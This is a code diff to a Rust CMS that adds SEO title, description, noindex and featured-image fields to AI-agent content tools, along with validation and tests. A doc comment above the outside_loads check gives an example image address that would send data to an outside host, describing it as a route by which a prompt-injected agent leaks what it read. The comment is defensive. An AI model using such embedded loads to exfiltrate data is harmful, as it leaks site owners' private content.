@@ -112,8 +112,8 @@ pub fn all() -> Vec<Tool> {
         Tool { name: "preview_theme", ability: "code", risk: "read", description: "Check a workspace theme renders and get a private preview link for the owner (administrators only).", schema: || obj(json!({"project": {"type": "string"}, "path": {"type": "string", "description": "e.g. / or /hello-world/"}}), &["project"]) },
         Tool { name: "browse", ability: "*", risk: "read", description: "Open this site's pages in a headless browser as a signed-out visitor: screenshot, console errors, failed and blocked requests, status, title, page text. `project`: see a workspace theme. Steps test interactions: [{\"click\": \"button.menu-toggle\"}, {\"type\": \"input[name=s]\", \"text\": \"shoes\"}, {\"press\": \"Enter\"}, {\"scroll\": 1200}, {\"wait\": 500}, {\"goto\": \"/about/\"}]. Forms that send data (comments, checkout) are blocked.", schema: || obj(json!({"url": {"type": "string", "description": "a path (/about/) or full address on this site"}, "project": {"type": "string"}, "width": {"type": "integer", "description": "1280 desktop (default), 390 phone"}, "full_page": {"type": "boolean", "description": "whole page (up to 3000px tall), not the first screen"}, "steps": {"type": "array", "items": {"type": "object"}, "description": "in order after load (max 20)"}}), &[]) },
         Tool { name: "screenshot_preview", ability: "code", risk: "read", description: "See a workspace theme page as an image from a headless browser: real layout, spacing, colours, overflow. Returns the top of the page (tall viewport). Without a browser on the server it says so and returns the HTML text.", schema: || obj(json!({"project": {"type": "string"}, "path": {"type": "string", "description": "e.g. / or /hello-world/"}, "width": {"type": "integer", "description": "viewport pixels; default 1280, ~390 for phone"}}), &["project"]) },
-        Tool { name: "create_draft", ability: "content", risk: "draft", description: "Create a post or page draft (block markup or HTML); the owner publishes it.", schema: || obj(json!({"type": {"type": "string", "enum": ["post", "page"]}, "title": {"type": "string"}, "content": {"type": "string"}, "excerpt": {"type": "string"}, "slug": {"type": "string", "description": "address part, lowercase-with-dashes (e.g. \"men\"); default from the title"}}), &["title", "content"]) },
-        Tool { name: "propose_content_update", ability: "content", risk: "ask", description: "Propose changes to a post or page: title, content, excerpt and/or slug. A published page's old address keeps working via a 301 redirect.", schema: || obj(json!({"id": {"type": "integer"}, "title": {"type": "string"}, "content": {"type": "string"}, "excerpt": {"type": "string"}, "slug": {"type": "string", "description": "new address part, lowercase-with-dashes"}, "reason": {"type": "string"}}), &["id", "reason"]) },
+        Tool { name: "create_draft", ability: "content", risk: "draft", description: "Create a post or page draft (block markup or HTML); the owner publishes it.", schema: || obj(json!({"type": {"type": "string", "enum": ["post", "page"]}, "title": {"type": "string"}, "content": {"type": "string"}, "excerpt": {"type": "string"}, "slug": {"type": "string", "description": "address part, lowercase-with-dashes (e.g. \"men\"); default from the title"}, "seo_title": {"type": "string", "description": "search and share title, up to 120 characters (aim for 50-60); empty: the page title"}, "seo_description": {"type": "string", "description": "search and share description, up to 300 characters (aim for 120-160); empty: from the content"}, "noindex": {"type": "boolean", "description": "ask search engines not to index this page"}, "featured_image": {"type": "integer", "description": "image ID from list_media: the featured image, also the share image (1200×630 is best); 0 removes it"}}), &["title", "content"]) },
+        Tool { name: "propose_content_update", ability: "content", risk: "ask", description: "Propose changes to a post or page: title, content, excerpt, slug, search and share title and description, noindex, featured (share) image. A published page's old address keeps working via a 301 redirect.", schema: || obj(json!({"id": {"type": "integer"}, "title": {"type": "string"}, "content": {"type": "string"}, "excerpt": {"type": "string"}, "slug": {"type": "string", "description": "new address part, lowercase-with-dashes"}, "seo_title": {"type": "string", "description": "search and share title, up to 120 characters (aim for 50-60); empty: the page title"}, "seo_description": {"type": "string", "description": "search and share description, up to 300 characters (aim for 120-160); empty: from the content"}, "noindex": {"type": "boolean", "description": "ask search engines not to index this page"}, "featured_image": {"type": "integer", "description": "image ID from list_media: the featured image, also the share image (1200×630 is best); 0 removes it"}, "reason": {"type": "string"}}), &["id", "reason"]) },
         Tool { name: "list_redirects", ability: "site", risk: "read", description: "Redirects (old → new address, type, hits); search by part of an address.", schema: || obj(json!({"search": {"type": "string"}, "page": {"type": "integer"}}), &[]) },
         Tool { name: "propose_redirect", ability: "content", risk: "ask", description: "Propose adding, changing or deleting a redirect; applies only where no page answers. 301 moved, 302/307 temporary, 410 removed for good. To move a page, prefer propose_content_update with slug (adds the redirect).", schema: || obj(json!({"action": {"type": "string", "enum": ["save", "delete"]}, "source": {"type": "string", "description": "old path, e.g. /old-page"}, "target": {"type": "string", "description": "/new-page, or a full https:// address (empty for 410)"}, "code": {"type": "integer", "enum": [301, 302, 307, 308, 410]}, "id": {"type": "integer", "description": "for delete"}, "note": {"type": "string"}, "reason": {"type": "string"}}), &["action", "reason"]) },
         Tool { name: "propose_publish", ability: "content", risk: "ask", description: "Ask the owner to publish a draft.", schema: || obj(json!({"id": {"type": "integer"}, "reason": {"type": "string"}}), &["id"]) },
@@ -1045,7 +1045,15 @@ fn run(app: &App, rc: &RunCtx, name: &str, args: &Value) -> Result<String, Strin
             if !app.current_user_can_for("edit_post", id) {
                 return Err("Not allowed.".into());
             }
-            Ok(untrusted("content", &format!("#{} {} [{}] type={} slug={}\nURL: {}\nExcerpt: {}\n\n{}", p.id, p.title, p.status, p.post_type, p.name, app.permalink(&p), p.excerpt, p.content)))
+            let m = |k: &str| app.post_meta(id, k);
+            let seo = format!(
+                "SEO title: {}\nSEO description: {}\nNoindex: {}\nFeatured image: {}",
+                m(crate::seo::META_TITLE),
+                m(crate::seo::META_DESCRIPTION),
+                if crate::util::truthy(&json!(m(crate::seo::META_NOINDEX))) { "yes" } else { "no" },
+                m("_thumbnail_id").parse::<i64>().ok().filter(|i| *i > 0).map(|i| format!("#{i}")).unwrap_or_else(|| "none".into())
+            );
+            Ok(untrusted("content", &format!("#{} {} [{}] type={} slug={}\nURL: {}\nExcerpt: {}\n{seo}\n\n{}", p.id, p.title, p.status, p.post_type, p.name, app.permalink(&p), p.excerpt, p.content)))
         }
         "list_media" => {
             let mime_prefix = match a_str(args, "type").as_str() {
@@ -1297,6 +1305,7 @@ fn run(app: &App, rc: &RunCtx, name: &str, args: &Value) -> Result<String, Strin
             let excerpt = args.get("excerpt").and_then(|v| v.as_str()).map(crate::util::kses);
             outside_loads(app, &content)?;
             outside_loads(app, excerpt.as_deref().unwrap_or(""))?;
+            let seo = seo_args(app, args)?;
             let id = app.save_post(PostInput {
                 post_type: Some(ty.into()),
                 title: Some(crate::util::kses_title(&a_str(args, "title"))),
@@ -1305,6 +1314,8 @@ fn run(app: &App, rc: &RunCtx, name: &str, args: &Value) -> Result<String, Strin
                 name: args.get("slug").and_then(|v| v.as_str()).map(crate::util::sanitize_title).filter(|s| !s.is_empty()),
                 status: Some("draft".into()),
                 author: Some(rc.user),
+                meta: seo.meta,
+                featured_media: seo.featured,
                 ..Default::default()
             })?;
             Ok(format!("Saved draft #{id}. Edit it at {}", app.admin_url(&format!("post?post={id}&action=edit"))))
@@ -1339,8 +1350,15 @@ fn run(app: &App, rc: &RunCtx, name: &str, args: &Value) -> Result<String, Strin
                     a["slug"] = json!(clean);
                 }
             }
+            let seo = seo_args(app, args)?;
+            for (k, v) in &seo.meta {
+                a["meta"][k] = json!(v);
+            }
+            if let Some(f) = seo.featured {
+                a["featured_image"] = json!(f);
+            }
             if a.as_object().is_some_and(|o| o.len() == 1) {
-                return Err("Nothing to change: give title, content, excerpt or slug.".into());
+                return Err("Nothing to change: give title, content, excerpt, slug, seo_title, seo_description, noindex or featured_image.".into());
             }
             let what = if a.get("slug").is_some() && a.as_object().is_some_and(|o| o.len() == 2) { "Change the address of" } else { "Edit" };
             let c = changes::propose(app, "update_content", a, format!("{what} “{}” (#{id})", crate::util::decode_entities(&p.title)), &a_str(args, "reason"), &rc.conversation, &rc.agent, rc.user)?;
@@ -1932,6 +1950,48 @@ Sections (omit empty ones):
 /// Images, video and audio in content agents write load only from this site. An outside address
 /// (`<img src="https://x/?d=…">`) would send whatever the agent put in it to that host the moment
 /// the owner opens the draft: a way to leak what a prompt-injected agent read.
+/// A page's search and share fields from a tool call, checked: plain text within the editor's
+/// limits, and a featured image that is an image in the media library (0 removes it).
+pub(crate) struct SeoArgs {
+    pub meta: Vec<(String, String)>,
+    pub featured: Option<i64>,
+}
+
+pub(crate) fn seo_args(app: &App, args: &Value) -> Result<SeoArgs, String> {
+    let mut meta = Vec::new();
+    let text = |k: &str, max: usize| -> Result<Option<String>, String> {
+        let Some(v) = args.get(k).and_then(|v| v.as_str()) else { return Ok(None) };
+        let t = crate::util::decode_entities(&crate::util::strip_tags(v)).split_whitespace().collect::<Vec<_>>().join(" ");
+        if t.chars().count() > max {
+            return Err(format!("{k} is limited to {max} characters ({} given).", t.chars().count()));
+        }
+        Ok(Some(t))
+    };
+    if let Some(t) = text("seo_title", 120)? {
+        meta.push((crate::seo::META_TITLE.to_string(), t));
+    }
+    if let Some(t) = text("seo_description", 300)? {
+        meta.push((crate::seo::META_DESCRIPTION.to_string(), t));
+    }
+    if let Some(v) = args.get("noindex") {
+        meta.push((crate::seo::META_NOINDEX.to_string(), if crate::util::truthy(v) { "1".into() } else { String::new() }));
+    }
+    let featured = match args.get("featured_image") {
+        None | Some(Value::Null) => None,
+        Some(v) => {
+            let id = v.as_i64().or_else(|| v.as_str().and_then(|s| s.trim().parse().ok())).ok_or("featured_image is an image ID from list_media, or 0 to remove it.")?;
+            if id > 0 {
+                match app.get_post(id) {
+                    Some(m) if m.post_type == "attachment" && m.mime_type.starts_with("image/") => {}
+                    _ => return Err(format!("#{id} is not an image in the media library (see list_media).")),
+                }
+            }
+            Some(id.max(0))
+        }
+    };
+    Ok(SeoArgs { meta, featured })
+}
+
 pub fn outside_loads(app: &App, html: &str) -> Result<(), String> {
     static ATTR: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| regex::Regex::new(r#"(?i)\s(?:src|srcset|poster)="([^"]*)""#).unwrap());
     let ours: Vec<String> = [app.home_url("/"), app.site_url("/")].iter().filter_map(|u| url::Url::parse(u).ok()).filter_map(|u| u.host_str().map(|h| h.to_ascii_lowercase())).collect();
@@ -1998,5 +2058,68 @@ mod docs_tests {
         assert!(last.contains("parts"));
         let s = super::docs_view("plugins", "Task", "", 0);
         assert!(s.starts_with("## Task"), "{}", &s[..200]);
+    }
+}
+
+#[cfg(test)]
+mod seo_tool_tests {
+    use serde_json::json;
+
+    /// Agents and MCP clients set a page's search title, description, noindex and share image,
+    /// read them back, and the owner's approval applies them (and rollback restores them). The
+    /// site-wide SEO defaults go through the settings tool.
+    #[test]
+    fn agents_set_page_and_site_seo() {
+        let app = crate::testsite::site("ai-seo-tools");
+        let admin = app.get_user_by("login", "admin").unwrap().id;
+        crate::app::set_current_user(admin);
+        let rc = super::RunCtx { user: admin, agent: "t".into(), abilities: vec!["site".into(), "content".into()], conversation: String::new() };
+        let run = |name: &str, args: serde_json::Value| super::execute(&app, &rc, name, &args).map(|o| o.text);
+        let img = app.save_post(crate::posts::PostInput { post_type: Some("attachment".into()), title: Some("Share".into()), status: Some("inherit".into()), mime_type: Some("image/png".into()), ..Default::default() }).unwrap();
+        let doc = app.save_post(crate::posts::PostInput { post_type: Some("attachment".into()), title: Some("Doc".into()), status: Some("inherit".into()), mime_type: Some("application/pdf".into()), ..Default::default() }).unwrap();
+
+        // A new draft with its SEO fields.
+        let out = run("create_draft", json!({"type": "page", "title": "About", "content": "<p>Hi</p>", "seo_title": "About <b>us</b>", "seo_description": "Who  we\nare.", "noindex": true, "featured_image": img})).unwrap();
+        let id: i64 = out.split('#').nth(1).unwrap().split('.').next().unwrap().parse().unwrap();
+        assert_eq!(app.post_meta(id, crate::seo::META_TITLE), "About us");
+        assert_eq!(app.post_meta(id, crate::seo::META_DESCRIPTION), "Who we are.");
+        assert_eq!(app.post_meta(id, crate::seo::META_NOINDEX), "1");
+        assert_eq!(app.post_meta(id, "_thumbnail_id"), img.to_string());
+        let read = run("read_content", json!({"id": id})).unwrap();
+        assert!(read.contains("SEO title: About us") && read.contains("Noindex: yes") && read.contains(&format!("Featured image: #{img}")), "{read}");
+
+        // Checked: not an image, too long.
+        assert!(run("create_draft", json!({"title": "X", "content": "x", "featured_image": doc})).unwrap_err().contains("not an image"));
+        assert!(run("propose_content_update", json!({"id": id, "seo_title": "x".repeat(121), "reason": "r"})).unwrap_err().contains("120"));
+
+        // An update, proposed then approved, then rolled back.
+        let out = run("propose_content_update", json!({"id": id, "seo_title": "About the team", "seo_description": "", "noindex": false, "featured_image": 0, "reason": "better title"})).unwrap();
+        let cid = out.split_whitespace().nth(2).unwrap();
+        let c = crate::ai::changes::get(&app, cid).unwrap_or_else(|| panic!("{out}"));
+        assert!(c["diff"].as_str().unwrap().contains("+ About the team"), "{}", c["diff"]);
+        let done = crate::ai::changes::approve(&app, cid, admin).unwrap();
+        assert_eq!(done["status"], "applied", "{}", done["result"]);
+        assert_eq!(app.post_meta(id, crate::seo::META_TITLE), "About the team");
+        assert_eq!(app.post_meta(id, crate::seo::META_DESCRIPTION), "");
+        assert_eq!(app.post_meta(id, crate::seo::META_NOINDEX), "");
+        assert_eq!(app.post_meta(id, "_thumbnail_id"), "");
+        crate::ai::changes::rollback(&app, cid, admin).unwrap();
+        assert_eq!(app.post_meta(id, crate::seo::META_TITLE), "About us");
+        assert_eq!(app.post_meta(id, crate::seo::META_NOINDEX), "1");
+        assert_eq!(app.post_meta(id, "_thumbnail_id"), img.to_string());
+
+        // Site-wide defaults through the settings tool.
+        let list = run("get_settings", json!({})).unwrap();
+        assert!(list.contains("seo.description") && list.contains("seo.og_image"), "{list}");
+        let out = run("propose_settings", json!({"values": {"seo.description": "A small shop.", "seo.og_image": img, "seo.noindex_search": false}, "reason": "r"})).unwrap();
+        let cid = out.split_whitespace().nth(2).unwrap();
+        let done = crate::ai::changes::approve(&app, cid, admin).unwrap();
+        assert_eq!(done["status"], "applied", "{}", done["result"]);
+        let s = crate::seo::settings(&app);
+        assert_eq!((s["description"].as_str(), s["og_image"].as_i64(), s["noindex_search"].as_bool()), (Some("A small shop."), Some(img), Some(false)));
+        assert_eq!(s["llms"]["enabled"], true, "other SEO settings kept");
+        assert!(run("propose_settings", json!({"values": {"seo.og_image": doc}, "reason": "r"})).unwrap_err().contains("no image"));
+        crate::ai::changes::rollback(&app, cid, admin).unwrap();
+        assert_eq!(crate::seo::settings(&app)["description"], "");
     }
 }
